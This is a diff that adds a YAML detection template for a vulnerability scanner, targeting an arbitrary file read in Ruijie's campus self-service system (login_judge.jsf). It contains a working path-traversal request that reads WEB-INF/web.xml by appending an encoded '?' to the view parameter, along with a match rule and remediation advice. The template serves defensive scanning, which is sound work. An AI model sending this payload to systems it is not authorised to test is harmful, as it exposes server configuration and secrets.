@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-ruijie-loginjudge-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/selfservice/selfservice/module/scgroup/web/login_judge.jsf?view=./WEB-INF/web.xml%3F"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "view 参数未过滤，尾部 ? 绕过后缀校验读取 WEB-INF/web.xml"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      <web-app
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 锐捷校园网自助服务
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷校园网自助服务系统 login_judge.jsf 任意文件读取漏洞
+    Description: |
+      锐捷校园网自助服务系统 login_judge.jsf 的 view 参数用于模板加载且未过滤，可用 ./WEB-INF/web.xml? 形式绕过限制读取部署描述符。
+      判定依据：响应包含 <web-app 部署描述符内容。
+      已知边界：web.xml 为空时不命中。
+    Solution: |
+      对 view 参数做白名单校验；升级官方补丁。
+  en:
+    Name: Ruijie Campus Self-Service login_judge.jsf Arbitrary File Read
+    Description: |
+      The view parameter of login_judge.jsf loads templates without validation; appending ? bypasses suffix checks to read WEB-INF/web.xml. Detection: response contains the <web-app descriptor.
+      Known limits: empty web.xml does not hit.
+    Solution: |
+      Whitelist the view parameter; apply vendor patches.
